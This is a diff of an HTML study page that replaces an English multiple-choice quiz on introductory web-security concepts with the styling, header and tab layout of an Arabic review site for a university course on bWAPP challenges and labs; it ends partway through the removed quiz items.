@@ -1,330 +1,2052 @@
 <!DOCTYPE html>
-<html lang="en">
+<html lang="ar" dir="rtl">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
-<title>Cyber Security Labs 1-4 — Quiz & Hands-On Guide</title>
-<style>
-:root{
-  --bg:#f6f7f9; --card:#ffffff; --text:#1a1d23; --sub:#5b6270; --border:#e3e5ea;
-  --accent:#2f6fed; --accent-ink:#0b3fa0; --good:#15803d; --good-bg:#e8f7ee;
-  --bad:#c0362c; --bad-bg:#fdeceb; --chip:#eef1f6;
-  color-scheme: light;
-}
-@media (prefers-color-scheme: dark){
-  :root:not([data-theme="light"]){
-    --bg:#15171c; --card:#1d2027; --text:#eef0f3; --sub:#9aa1ae; --border:#2c3038;
-    --accent:#5b8cff; --accent-ink:#bcd0ff; --good:#4ade80; --good-bg:#12331f;
-    --bad:#f87171; --bad-bg:#3a1a18; --chip:#262a33;
-    color-scheme: dark;
-  }
-}
-:root[data-theme="dark"]{
-  --bg:#15171c; --card:#1d2027; --text:#eef0f3; --sub:#9aa1ae; --border:#2c3038;
-  --accent:#5b8cff; --accent-ink:#bcd0ff; --good:#4ade80; --good-bg:#12331f;
-  --bad:#f87171; --bad-bg:#3a1a18; --chip:#262a33;
-  color-scheme: dark;
-}
-*{box-sizing:border-box}
-html,body{margin:0;padding:0}
-body{
-  background:var(--bg); color:var(--text);
-  font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
-  padding-top:env(safe-area-inset-top,0px); padding-bottom:env(safe-area-inset-bottom,0px);
-}
-html{scroll-padding-top:env(safe-area-inset-top,0px);}
-.wrap{max-width:760px;margin:0 auto;padding:1.25rem 1rem 4rem}
-h1{font-size:1.4rem;margin:.2rem 0 .1rem}
-.sub{color:var(--sub);font-size:.9rem;margin-bottom:1rem}
-.tabs{position:sticky;top:0;z-index:5;display:flex;gap:6px;background:var(--bg);padding:.6rem 0;border-bottom:1px solid var(--border)}
-.tab{flex:1;padding:.55rem .6rem;border-radius:10px;border:1px solid var(--border);background:var(--card);color:var(--text);font-size:.92rem;cursor:pointer;text-align:center}
-.tab.active{background:var(--accent);border-color:var(--accent);color:#fff}
-.view{display:none;padding-top:1rem}
-.view.active{display:block}
-.card{background:var(--card);border:1px solid var(--border);border-radius:14px;padding:1rem;margin-bottom:.9rem}
-.qhead{display:flex;justify-content:space-between;align-items:baseline;font-size:.78rem;color:var(--sub);margin-bottom:.3rem}
-.qtext{font-size:1.02rem;font-weight:600;margin-bottom:.7rem}
-.opt{display:block;width:100%;text-align:left;padding:.6rem .7rem;margin-bottom:.45rem;border-radius:10px;border:1px solid var(--border);background:var(--bg);color:var(--text);font-size:.92rem;cursor:pointer}
-.opt:hover{border-color:var(--accent)}
-.opt.correct{background:var(--good-bg);border-color:var(--good);color:var(--good)}
-.opt.wrong{background:var(--bad-bg);border-color:var(--bad);color:var(--bad)}
-.opt[disabled]{cursor:default}
-.explain{display:none;margin-top:.5rem;font-size:.85rem;color:var(--sub);border-top:1px dashed var(--border);padding-top:.5rem}
-.explain.show{display:block}
-.scorebar{position:sticky;top:48px;z-index:4;background:var(--bg);padding:.4rem 0 .6rem;font-size:.85rem;color:var(--sub);border-bottom:1px solid var(--border);margin-bottom:.3rem}
-#score-num{color:var(--accent-ink);font-weight:600}
-.pill{display:inline-block;background:var(--chip);color:var(--sub);font-size:.72rem;padding:.15rem .5rem;border-radius:999px;margin-right:.3rem}
-.lab-nav{display:flex;flex-wrap:wrap;gap:6px;margin-bottom:1rem}
-.lchip{padding:.4rem .7rem;border-radius:999px;border:1px solid var(--border);background:var(--card);font-size:.85rem;cursor:pointer;color:var(--text)}
-.lchip.active{background:var(--accent);color:#fff;border-color:var(--accent)}
-.labsec{display:none}
-.labsec.active{display:block}
-h2.ltitle{font-size:1.1rem;margin:.2rem 0 .8rem}
-.step{display:flex;gap:.6rem;padding:.65rem 0;border-bottom:1px solid var(--border)}
-.step:last-child{border-bottom:none}
-.stepnum{flex:0 0 24px;height:24px;border-radius:50%;background:var(--chip);color:var(--accent-ink);font-size:.78rem;font-weight:600;display:flex;align-items:center;justify-content:center}
-.steptxt{font-size:.92rem;line-height:1.45}
-.steptxt b{color:var(--text)}
-code{background:var(--chip);padding:.1rem .35rem;border-radius:6px;font-size:.85em}
-.exbox{background:var(--chip);border-left:3px solid var(--accent);padding:.6rem .7rem;border-radius:0 8px 8px 0;margin:.5rem 0 1rem;font-size:.85rem}
-.restart{display:block;width:100%;padding:.6rem;margin-top:.5rem;border-radius:10px;border:1px solid var(--border);background:var(--card);color:var(--text);cursor:pointer}
-</style>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>مراجعة مشروع الأمن السيبراني (INF 423) — 19 تحدي bWAPP + 8 لابات</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;800&family=JetBrains+Mono:wght@400;600&display=swap" rel="stylesheet" />
+  <style>
+    :root {
+      --bg: #f8fafc;
+      --surface: #ffffff;
+      --surface-2: #f1f5f9;
+      --border: #e2e8f0;
+      --text: #0f172a;
+      --text-muted: #475569;
+      --primary: #1d4ed8;
+      --primary-soft: #eff6ff;
+      --primary-border: #bfdbfe;
+      --accent: #0f766e;
+      --accent-soft: #f0fdfa;
+      --warn: #b45309;
+      --warn-soft: #fffbeb;
+      --danger: #b91c1c;
+      --danger-soft: #fef2f2;
+      --ok: #15803d;
+      --ok-soft: #f0fdf4;
+      --code-bg: #0f172a;
+      --code-text: #e2e8f0;
+      --shadow: 0 1px 3px rgba(15, 23, 42, 0.06), 0 1px 2px rgba(15, 23, 42, 0.04);
+      --radius: 14px;
+    }
+
+    html.dark {
+      --bg: #0b1120;
+      --surface: #111827;
+      --surface-2: #1e293b;
+      --border: #263248;
+      --text: #f1f5f9;
+      --text-muted: #94a3b8;
+      --primary: #60a5fa;
+      --primary-soft: rgba(59, 130, 246, 0.14);
+      --primary-border: rgba(96, 165, 250, 0.35);
+      --accent: #2dd4bf;
+      --accent-soft: rgba(45, 212, 191, 0.12);
+      --warn: #fbbf24;
+      --warn-soft: rgba(251, 191, 36, 0.12);
+      --danger: #f87171;
+      --danger-soft: rgba(248, 113, 113, 0.12);
+      --ok: #4ade80;
+      --ok-soft: rgba(74, 222, 128, 0.12);
+      --code-bg: #060a14;
+      --code-text: #e2e8f0;
+      --shadow: 0 2px 6px rgba(0, 0, 0, 0.35);
+    }
+
+    * { box-sizing: border-box; }
+
+    body {
+      margin: 0;
+      background: var(--bg);
+      color: var(--text);
+      font-family: 'Cairo', 'Segoe UI', Tahoma, sans-serif;
+      line-height: 1.75;
+      -webkit-font-smoothing: antialiased;
+    }
+
+    code, pre, .mono {
+      font-family: 'JetBrains Mono', Consolas, monospace;
+      direction: ltr;
+      unicode-bidi: isolate;
+    }
+
+    .inline-code {
+      background: var(--surface-2);
+      border: 1px solid var(--border);
+      padding: 1px 6px;
+      border-radius: 6px;
+      font-size: 0.86em;
+      color: var(--primary);
+    }
+
+    .container {
+      max-width: 1080px;
+      margin: 0 auto;
+      padding: 20px 16px 64px;
+    }
+
+    /* Header */
+    .topbar {
+      background: var(--surface);
+      border-bottom: 1px solid var(--border);
+      position: sticky;
+      top: 0;
+      z-index: 40;
+      backdrop-filter: blur(8px);
+    }
+
+    .topbar-inner {
+      max-width: 1080px;
+      margin: 0 auto;
+      padding: 12px 16px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+      flex-wrap: wrap;
+    }
+
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .brand-badge {
+      width: 38px;
+      height: 38px;
+      border-radius: 10px;
+      background: var(--primary);
+      color: #fff;
+      display: grid;
+      place-items: center;
+      font-weight: 800;
+      font-size: 1.05rem;
+      flex-shrink: 0;
+    }
+
+    .brand h1 {
+      margin: 0;
+      font-size: 1.08rem;
+      font-weight: 800;
+      line-height: 1.3;
+    }
+
+    .brand p {
+      margin: 0;
+      font-size: 0.8rem;
+      color: var(--text-muted);
+    }
+
+    .topbar-actions {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      flex-wrap: wrap;
+    }
+
+    .progress-pill {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      background: var(--surface-2);
+      border: 1px solid var(--border);
+      padding: 6px 12px;
+      border-radius: 999px;
+      font-size: 0.82rem;
+      font-weight: 700;
+      color: var(--text);
+    }
+
+    .progress-bar-mini {
+      width: 64px;
+      height: 6px;
+      background: var(--border);
+      border-radius: 999px;
+      overflow: hidden;
+    }
+
+    .progress-bar-mini > span {
+      display: block;
+      height: 100%;
+      background: var(--ok);
+      width: 0%;
+      transition: width 0.25s ease;
+    }
+
+    .icon-btn {
+      background: var(--surface-2);
+      border: 1px solid var(--border);
+      color: var(--text);
+      padding: 7px 12px;
+      border-radius: 10px;
+      cursor: pointer;
+      font-family: inherit;
+      font-size: 0.84rem;
+      font-weight: 700;
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      transition: 0.15s ease;
+    }
+
+    .icon-btn:hover {
+      border-color: var(--primary);
+      color: var(--primary);
+    }
+
+    /* Project Banner */
+    .hero {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      padding: 20px 22px;
+      margin-bottom: 18px;
+      box-shadow: var(--shadow);
+    }
+
+    .hero-top {
+      display: flex;
+      justify-content: space-between;
+      align-items: flex-start;
+      gap: 16px;
+      flex-wrap: wrap;
+    }
+
+    .hero h2 {
+      margin: 0 0 6px;
+      font-size: 1.35rem;
+      font-weight: 800;
+    }
+
+    .hero-desc {
+      margin: 0;
+      color: var(--text-muted);
+      font-size: 0.94rem;
+      max-width: 720px;
+    }
+
+    .meta-chips {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 8px;
+      margin-top: 14px;
+    }
+
+    .chip {
+      background: var(--surface-2);
+      border: 1px solid var(--border);
+      padding: 4px 10px;
+      border-radius: 8px;
+      font-size: 0.8rem;
+      color: var(--text-muted);
+    }
+
+    .chip strong { color: var(--text); }
+
+    /* Navigation Tabs */
+    .tabs {
+      display: flex;
+      gap: 8px;
+      flex-wrap: wrap;
+      margin-bottom: 20px;
+      background: var(--surface);
+      border: 1px solid var(--border);
+      padding: 8px;
+      border-radius: var(--radius);
+      box-shadow: var(--shadow);
+    }
+
+    .tab-btn {
+      flex: 1 1 180px;
+      padding: 10px 14px;
+      border-radius: 10px;
+      border: 1px solid transparent;
+      background: transparent;
+      color: var(--text-muted);
+      font-family: inherit;
+      font-size: 0.92rem;
+      font-weight: 700;
+      cursor: pointer;
+      transition: 0.15s ease;
+      text-align: center;
+    }
+
+    .tab-btn:hover {
+      background: var(--surface-2);
+      color: var(--text);
+    }
+
+    .tab-btn.active {
+      background: var(--primary);
+      color: #ffffff;
+      box-shadow: 0 2px 6px rgba(29, 78, 216, 0.25);
+    }
+
+    /* Section Header */
+    .section-head {
+      margin: 6px 0 16px;
+    }
+
+    .section-head h3 {
+      margin: 0 0 4px;
+      font-size: 1.2rem;
+      font-weight: 800;
+    }
+
+    .section-head p {
+      margin: 0;
+      color: var(--text-muted);
+      font-size: 0.92rem;
+    }
+
+    /* Deep Dive Cards (First 4) */
+    .deep-card {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      padding: 22px;
+      margin-bottom: 18px;
+      box-shadow: var(--shadow);
+    }
+
+    .deep-card-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+      flex-wrap: wrap;
+      padding-bottom: 14px;
+      border-bottom: 1px solid var(--border);
+      margin-bottom: 16px;
+    }
+
+    .challenge-title-wrap {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+    }
+
+    .num-badge {
+      width: 40px;
+      height: 40px;
+      border-radius: 10px;
+      background: var(--primary-soft);
+      border: 1px solid var(--primary-border);
+      color: var(--primary);
+      display: grid;
+      place-items: center;
+      font-weight: 800;
+      font-size: 1.05rem;
+      flex-shrink: 0;
+    }
+
+    .challenge-title-wrap h4 {
+      margin: 0;
+      font-size: 1.12rem;
+      font-weight: 800;
+    }
+
+    .challenge-sub {
+      display: flex;
+      gap: 8px;
+      flex-wrap: wrap;
+      margin-top: 4px;
+      font-size: 0.8rem;
+      color: var(--text-muted);
+    }
+
+    .tag {
+      display: inline-flex;
+      align-items: center;
+      padding: 2px 8px;
+      border-radius: 6px;
+      font-size: 0.76rem;
+      font-weight: 700;
+      border: 1px solid var(--border);
+      background: var(--surface-2);
+      color: var(--text-muted);
+    }
+
+    .tag.primary { background: var(--primary-soft); border-color: var(--primary-border); color: var(--primary); }
+    .tag.accent { background: var(--accent-soft); border-color: transparent; color: var(--accent); }
+    .tag.warn { background: var(--warn-soft); border-color: transparent; color: var(--warn); }
+    .tag.ok { background: var(--ok-soft); border-color: transparent; color: var(--ok); }
+
+    .grid-2 {
+      display: grid;
+      grid-template-columns: repeat(2, minmax(0, 1fr));
+      gap: 14px;
+      margin-bottom: 14px;
+    }
+
+    @media (max-width: 768px) {
+      .grid-2 { grid-template-columns: 1fr; }
+    }
+
+    .info-box {
+      background: var(--surface-2);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      padding: 14px 16px;
+    }
+
+    .info-box.highlight-warn {
+      background: var(--warn-soft);
+      border-color: rgba(180, 83, 9, 0.22);
+    }
+
+    .info-box.highlight-ok {
+      background: var(--ok-soft);
+      border-color: rgba(21, 128, 61, 0.22);
+    }
+
+    .info-box.highlight-blue {
+      background: var(--primary-soft);
+      border-color: var(--primary-border);
+    }
+
+    .box-label {
+      font-size: 0.86rem;
+      font-weight: 800;
+      margin-bottom: 6px;
+      display: flex;
+      align-items: center;
+      gap: 6px;
+    }
+
+    .info-box p, .info-box ul, .info-box ol {
+      margin: 0;
+      font-size: 0.92rem;
+    }
+
+    .info-box ul, .info-box ol {
+      padding-right: 18px;
+    }
+
+    .info-box li + li {
+      margin-top: 4px;
+    }
+
+    /* Code / Payload Block */
+    .code-wrap {
+      position: relative;
+      background: var(--code-bg);
+      color: var(--code-text);
+      border-radius: 10px;
+      padding: 12px 14px;
+      margin: 10px 0;
+      direction: ltr;
+      text-align: left;
+      overflow-x: auto;
+      border: 1px solid rgba(148, 163, 184, 0.2);
+    }
+
+    .code-wrap pre {
+      margin: 0;
+      font-size: 0.86rem;
+      line-height: 1.55;
+      white-space: pre-wrap;
+      word-break: break-word;
+    }
+
+    .copy-btn {
+      position: absolute;
+      top: 8px;
+      right: 8px;
+      background: rgba(255, 255, 255, 0.12);
+      color: #f8fafc;
+      border: 1px solid rgba(255, 255, 255, 0.2);
+      border-radius: 6px;
+      padding: 3px 9px;
+      font-size: 0.74rem;
+      font-family: 'Cairo', sans-serif;
+      cursor: pointer;
+    }
+
+    .copy-btn:hover { background: rgba(255, 255, 255, 0.22); }
+
+    .payload-parts {
+      display: grid;
+      gap: 8px;
+      margin-top: 10px;
+    }
+
+    .part-row {
+      display: flex;
+      align-items: flex-start;
+      gap: 10px;
+      background: var(--surface);
+      border: 1px solid var(--border);
+      padding: 8px 12px;
+      border-radius: 8px;
+      font-size: 0.88rem;
+    }
+
+    .part-token {
+      background: var(--code-bg);
+      color: #38bdf8;
+      padding: 2px 8px;
+      border-radius: 6px;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 0.82rem;
+      direction: ltr;
+      white-space: nowrap;
+      flex-shrink: 0;
+    }
+
+    /* Filter Bar for 19 Challenges */
+    .filter-bar {
+      display: flex;
+      gap: 10px;
+      flex-wrap: wrap;
+      align-items: center;
+      margin-bottom: 16px;
+      background: var(--surface);
+      border: 1px solid var(--border);
+      padding: 12px 14px;
+      border-radius: var(--radius);
+    }
+
+    .search-input {
+      flex: 1 1 220px;
+      padding: 9px 12px;
+      border-radius: 10px;
+      border: 1px solid var(--border);
+      background: var(--surface-2);
+      color: var(--text);
+      font-family: inherit;
+      font-size: 0.9rem;
+      outline: none;
+    }
+
+    .search-input:focus { border-color: var(--primary); }
+
+    .filter-pills {
+      display: flex;
+      gap: 6px;
+      flex-wrap: wrap;
+    }
+
+    .filter-pill {
+      padding: 6px 11px;
+      border-radius: 8px;
+      border: 1px solid var(--border);
+      background: var(--surface-2);
+      color: var(--text-muted);
+      font-family: inherit;
+      font-size: 0.8rem;
+      font-weight: 700;
+      cursor: pointer;
+    }
+
+    .filter-pill.active {
+      background: var(--primary);
+      border-color: var(--primary);
+      color: #fff;
+    }
+
+    /* Compact Challenge Accordion Cards */
+    .ch-card {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      margin-bottom: 12px;
+      box-shadow: var(--shadow);
+      overflow: hidden;
+    }
+
+    .ch-card.done-card {
+      border-right: 4px solid var(--ok);
+    }
+
+    .ch-head {
+      padding: 14px 18px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+      cursor: pointer;
+      user-select: none;
+    }
+
+    .ch-head:hover { background: var(--surface-2); }
+
+    .ch-head-right {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      min-width: 0;
+    }
+
+    .ch-num {
+      width: 34px;
+      height: 34px;
+      border-radius: 8px;
+      background: var(--surface-2);
+      border: 1px solid var(--border);
+      display: grid;
+      place-items: center;
+      font-weight: 800;
+      font-size: 0.9rem;
+      flex-shrink: 0;
+    }
+
+    .ch-num.top4 {
+      background: var(--primary-soft);
+      border-color: var(--primary-border);
+      color: var(--primary);
+    }
+
+    .ch-title {
+      font-weight: 800;
+      font-size: 0.98rem;
+    }
+
+    .ch-mini {
+      font-size: 0.82rem;
+      color: var(--text-muted);
+      margin-top: 2px;
+    }
+
+    .ch-head-left {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      flex-shrink: 0;
+    }
+
+    .done-btn {
+      padding: 5px 10px;
+      border-radius: 8px;
+      border: 1px solid var(--border);
+      background: var(--surface-2);
+      color: var(--text-muted);
+      font-family: inherit;
+      font-size: 0.78rem;
+      font-weight: 700;
+      cursor: pointer;
+    }
+
+    .done-btn.checked {
+      background: var(--ok-soft);
+      border-color: var(--ok);
+      color: var(--ok);
+    }
+
+    .chev {
+      font-size: 0.85rem;
+      color: var(--text-muted);
+      transition: transform 0.2s ease;
+    }
+
+    .ch-card.open .chev { transform: rotate(180deg); }
+
+    .ch-body {
+      display: none;
+      padding: 16px 18px 18px;
+      border-top: 1px solid var(--border);
+      background: var(--bg);
+    }
+
+    .ch-card.open .ch-body { display: block; }
+
+    /* Labs Grid */
+    .lab-card {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      padding: 18px 20px;
+      margin-bottom: 14px;
+      box-shadow: var(--shadow);
+    }
+
+    .lab-head {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
+      flex-wrap: wrap;
+      margin-bottom: 10px;
+      padding-bottom: 10px;
+      border-bottom: 1px solid var(--border);
+    }
+
+    .lab-head h4 {
+      margin: 0;
+      font-size: 1.05rem;
+      font-weight: 800;
+    }
+
+    .lab-points {
+      margin: 0;
+      padding-right: 18px;
+      font-size: 0.92rem;
+    }
+
+    .lab-points li + li { margin-top: 6px; }
+
+    /* Tables */
+    .table-wrap {
+      overflow-x: auto;
+      margin: 12px 0;
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      background: var(--surface);
+    }
+
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      font-size: 0.86rem;
+    }
+
+    th, td {
+      padding: 9px 12px;
+      border-bottom: 1px solid var(--border);
+      text-align: right;
+      vertical-align: top;
+    }
+
+    th {
+      background: var(--surface-2);
+      font-weight: 800;
+      color: var(--text);
+    }
+
+    tr:last-child td { border-bottom: none; }
+
+    /* Defense Q&A + Quiz */
+    .qa-item {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      padding: 14px 16px;
+      margin-bottom: 10px;
+      box-shadow: var(--shadow);
+    }
+
+    .qa-q {
+      font-weight: 800;
+      color: var(--primary);
+      margin-bottom: 6px;
+      font-size: 0.96rem;
+    }
+
+    .qa-a {
+      margin: 0;
+      font-size: 0.91rem;
+      color: var(--text);
+    }
+
+    .quiz-card {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      padding: 18px 20px;
+      margin-bottom: 14px;
+      box-shadow: var(--shadow);
+    }
+
+    .quiz-q {
+      font-weight: 800;
+      margin-bottom: 10px;
+      font-size: 0.97rem;
+    }
+
+    .quiz-opts {
+      display: grid;
+      gap: 8px;
+    }
+
+    .quiz-opt {
+      text-align: right;
+      padding: 10px 12px;
+      border-radius: 10px;
+      border: 1px solid var(--border);
+      background: var(--surface-2);
+      color: var(--text);
+      font-family: inherit;
+      font-size: 0.9rem;
+      cursor: pointer;
+      transition: 0.12s ease;
+    }
+
+    .quiz-opt:hover:not(:disabled) { border-color: var(--primary); }
+    .quiz-opt.correct { background: var(--ok-soft); border-color: var(--ok); color: var(--ok); font-weight: 700; }
+    .quiz-opt.wrong { background: var(--danger-soft); border-color: var(--danger); color: var(--danger); }
+
+    .quiz-exp {
+      margin-top: 10px;
+      padding: 10px 12px;
+      border-radius: 8px;
+      background: var(--primary-soft);
+      border: 1px solid var(--primary-border);
+      font-size: 0.87rem;
+      display: none;
+    }
+
+    .quiz-exp.show { display: block; }
+
+    .link-btn {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      padding: 6px 12px;
+      border-radius: 8px;
+      background: var(--surface-2);
+      border: 1px solid var(--border);
+      color: var(--primary);
+      text-decoration: none;
+      font-size: 0.82rem;
+      font-weight: 700;
+    }
+
+    .link-btn:hover { border-color: var(--primary); }
+
+    .hidden { display: none !important; }
+  </style>
 </head>
 <body>
-<div class="wrap">
-<h1>Cyber Security — Labs 1 to 4</h1>
-<div class="sub">50-question quiz covering all four labs, plus every hands-on exercise explained step by step in simple language.</div>
+  <header class="topbar">
+    <div class="topbar-inner">
+      <div class="brand">
+        <div class="brand-badge">🛡️</div>
+        <div>
+          <h1>مراجعة مشروع الأمن السيبراني (INF 423)</h1>
+          <p>ملخص شامل بالعربي للـ 19 تحدي في bWAPP + الـ 8 لابات</p>
+        </div>
+      </div>
 
-<div class="tabs">
-  <button class="tab active" data-view="quiz">Quiz (50)</button>
-  <button class="tab" data-view="hands">Hands-on guide</button>
-</div>
+      <div class="topbar-actions">
+        <div class="progress-pill" title="تقدم المراجعة">
+          <span id="progressText">0 / 19 تم مراجعتها</span>
+          <div class="progress-bar-mini"><span id="progressBar"></span></div>
+        </div>
+        <button class="icon-btn" id="themeToggle" type="button">🌙 الوضع الليلي</button>
+      </div>
+    </div>
+  </header>
 
-<div id="quiz" class="view active">
-  <div class="scorebar">Score: <span id="score-num">0</span> / <span id="score-total">50</span> answered correctly &middot; <span id="answered-num">0</span>/50 answered</div>
-  <div id="quiz-list"></div>
-  <button class="restart" id="restart-btn">Reset quiz</button>
-</div>
+  <main class="container">
+    <section class="hero">
+      <div class="hero-top">
+        <div>
+          <h2>bWAPP Comprehensive Exploitation &amp; Mitigation</h2>
+          <p class="hero-desc">
+            موقع مراجعة بسيط وواضح يشرح كل تحديات المشروع الـ <strong>19</strong> على مستوى الأمان <strong>Medium</strong> (مع تركيز خاص وتفصيل كامل على <strong>أول 4 تحديات</strong>)، بالإضافة إلى ملخص عملي للـ <strong>8 لابات</strong> وأسئلة المناقشة المتوقعة.
+          </p>
+        </div>
+      </div>
+      <div class="meta-chips">
+        <span class="chip">🎓 جامعة عين شمس — حاسبات ومعلومات</span>
+        <span class="chip">👩‍🏫 إشراف: <strong>Dr. Alshaimaa Abo-alian</strong></span>
+        <span class="chip">👨‍💻 المعيد: <strong>Ragab S. Bakhit</strong></span>
+        <span class="chip">👥 الفريق: <strong>محمد أشرف</strong> • <strong>معاذ أحمد</strong> • <strong>محمود سعد</strong></span>
+      </div>
+    </section>
 
-<div id="hands" class="view">
-  <div class="lab-nav" id="lab-nav"></div>
-  <div id="lab-content"></div>
-</div>
+    <nav class="tabs" role="tablist">
+      <button class="tab-btn active" data-tab="top4" type="button">⭐ أول 4 تحديات (شرح تفصيلي)</button>
+      <button class="tab-btn" data-tab="all19" type="button">📋 الـ 19 تحدي كاملين</button>
+      <button class="tab-btn" data-tab="labs" type="button">🧪 ملخص الـ 8 لابات</button>
+      <button class="tab-btn" data-tab="defense" type="button">🎯 أسئلة المناقشة + اختبار</button>
+    </nav>
 
-</div>
+    <!-- TAB 1: TOP 4 -->
+    <section id="tab-top4"></section>
 
-<script>
-const Q = [
-["Lab1","What does the CIA triad stand for?",["Confidentiality, Integrity, Availability","Control, Identity, Access","Confidentiality, Isolation, Authentication","Cyber, Information, Access"],0,"CIA = Confidentiality, Integrity, Availability — the three core goals of security."],
-["Lab1","Which OWASP Top 10 (2021) category is ranked A01?",["Injection","Broken Access Control","Security Misconfiguration","Cryptographic Failures"],1,"In the 2021 list, Broken Access Control moved to the #1 spot."],
-["Lab1","What does the client do in a web application's client-server model?",["Stores the database","Displays pages and sends requests to the server","Executes business logic","Hosts the server-side code"],1,"The client (browser) shows the UI, takes input, and sends requests to the server."],
-["Lab1","Which part of an HTTP request line tells the server what action to perform?",["The Host header","The HTTP method (e.g. GET, POST)","The User-Agent","The Cookie"],1,"The method (GET, POST, PUT, DELETE...) says what action is being requested."],
-["Lab1","Which HTTP method is safe and idempotent, meaning it shouldn't change server state?",["GET","POST","PUT","DELETE"],0,"GET only retrieves data and should have no side effects."],
-["Lab1","What does an HTTP status code of 404 mean?",["Server error","Resource not found","Unauthorized","Request successful"],1,"404 Not Found means the server couldn't find the requested resource."],
-["Lab1","What does a 401 status code indicate?",["The request succeeded","The resource moved permanently","Authentication is required","The server is down"],2,"401 Unauthorized means the client must authenticate to access the resource."],
-["Lab1","Which header tells the server which website (virtual host) the browser wants?",["User-Agent","Host","Accept","Cookie"],1,"The Host header lets one server IP serve multiple websites by name."],
-["Lab1","What is the main purpose of HTTPS compared to plain HTTP?",["Faster page loading","Encrypts data in transit using SSL/TLS","Removes the need for a server","Compresses images automatically"],1,"HTTPS layers SSL/TLS over HTTP to encrypt and protect the communication."],
-["Lab1","Which vulnerability involves attackers injecting malicious SQL through user input?",["XSS","SQL Injection","CSRF","SSRF"],1,"SQL Injection manipulates input to run unintended SQL commands against the database."],
-["Lab1","CSRF attacks work by tricking a user into:",["Revealing their password directly","Unknowingly performing actions using their active session","Installing malware","Changing their DNS settings"],1,"CSRF abuses an authenticated session to perform actions the user didn't intend."],
-["Lab1","Which Cache-Control directive means the response must never be stored anywhere?",["public","private","no-cache","no-store"],3,"no-store forbids caching the response anywhere, protecting sensitive data."],
-["Lab1","What does a web application pentest involve that basic security testing does not?",["Only automated scanning","Actively attempting to exploit found vulnerabilities","Writing documentation only","Avoiding all manual testing"],1,"Pentesting goes further than identifying flaws — it tries to actually exploit them in a controlled way."],
+    <!-- TAB 2: ALL 19 -->
+    <section id="tab-all19" class="hidden">
+      <div class="section-head">
+        <h3>كل التحديات الـ 19 المطلوبة في المشروع (مستوى Medium)</h3>
+        <p>اضغط على أي تحدي عشان تشوف الفكرة بالعربي، الثغرة، تخطي الـ Medium، الخطوات، والحماية — وعَلّم على اللي خلصت مذاكرته.</p>
+      </div>
+      <div class="filter-bar">
+        <input id="searchInput" class="search-input" type="search" placeholder="ابحث باسم التحدي، الـ Payload، أو اسم الثغرة..." />
+        <div class="filter-pills" id="filterPills">
+          <button class="filter-pill active" data-cat="all" type="button">الكل (19)</button>
+          <button class="filter-pill" data-cat="A1" type="button">A1: Injection (1-7)</button>
+          <button class="filter-pill" data-cat="A2" type="button">A2: Auth &amp; Session (8-9)</button>
+          <button class="filter-pill" data-cat="A3" type="button">A3: XSS (10-11)</button>
+          <button class="filter-pill" data-cat="A4A6" type="button">A4-A6: IDOR / Files / Crypto (12-14)</button>
+          <button class="filter-pill" data-cat="A7Plus" type="button">A7-A8 &amp; Upload (15-19)</button>
+        </div>
+      </div>
+      <div id="all19List"></div>
+    </section>
 
-["Lab2","What is HTTP method tampering?",["Encrypting HTTP traffic","Manipulating the HTTP method to trick the app into unintended behavior","Compressing HTTP headers","Blocking HTTP traffic with a firewall"],1,"It's changing the request method (e.g. GET to DELETE) to make the app do something it shouldn't."],
-["Lab2","Which command-line tool was used to send raw HTTP requests like GET, PUT, and DELETE?",["Wireshark","dirb","curl","Burp Repeater"],2,"curl is a lightweight CLI tool for crafting and sending HTTP requests directly."],
-["Lab2","What is dirb used for?",["Capturing network packets","Finding hidden directories and files on a web server","Encrypting traffic","Editing HTTP headers"],1,"dirb brute-forces common directory/file names to discover hidden paths."],
-["Lab2","In the lab, which module enabled on the Apache server allowed file upload via the PUT method?",["mod_php","Webdav","mod_rewrite","CGI"],1,"The Webdav module let files be uploaded directly with an HTTP PUT request."],
-["Lab2","What tool captures raw network packets to show exactly what happens before it reaches the server?",["Wireshark","Burp Suite","dirb","curl"],0,"Wireshark is a packet analyzer that shows low-level network/TCP/HTTP traffic."],
-["Lab2","In the TCP 3-way handshake, what is the correct order of flags?",["ACK, SYN, SYN-ACK","SYN, SYN-ACK, ACK","SYN-ACK, SYN, ACK","ACK, ACK, SYN"],1,"Client sends SYN, server replies SYN-ACK, client confirms with ACK."],
-["Lab2","What does a web proxy like Burp Suite primarily let a tester do?",["Only view encrypted traffic without modifying it","Intercept, analyze, and modify requests/responses between client and server","Replace the web server","Automatically fix vulnerabilities"],1,"A web proxy sits in the middle (Man-in-the-Middle) so the tester can inspect and edit traffic."],
